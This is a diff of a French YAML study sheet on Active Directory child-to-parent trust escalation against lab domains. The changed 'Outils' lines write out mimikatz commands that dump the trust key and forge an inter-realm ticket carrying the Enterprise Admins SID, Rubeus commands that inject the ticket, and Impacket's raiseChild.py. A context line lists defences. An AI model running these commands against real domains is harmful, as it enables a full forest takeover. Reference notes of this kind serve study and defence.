@@ -36,5 +36,6 @@ sections:
       - "**Parade** : réinitialiser les clés de confiance deux fois, filtre de SID, confiances sélectives plutôt que forêt entière."
   - titre: Outils
     points:
-      - "mimikatz `kerberos::golden /domain:enfant.lab /target:parent.lab /rc4:<hash> /user:utilisateur /service:krbtgt /sid:S-1-5-21-… /sids:…`"
-      - "Rubeus `asktgs` avec le TGT inter-domaine forgé."
+
+      - "mimikatz `kerberos::golden /domain:enfant.lab /sid:S-1-5-21-…-enfant /sids:S-1-5-21-…-parent-519 /rc4:<clé_de_confiance> /user:utilisateur /service:krbtgt /target:parent.lab /ticket:confiance.kirbi` — `/sids:` ajoute les Enterprise Admins du parent dans le PAC ; `/rc4:` est la clé du compte de confiance `ENFANT$` (`lsadump::trust /patch` sur un DC enfant)."
+      - "`Rubeus.exe asktgs /ticket:confiance.kirbi /service:cifs/dc01.parent.lab /ptt` (ou `/altservice:ldap,host`) ; Impacket `raiseChild.py` automatise toute la chaîne (fiche ExtraSID)."
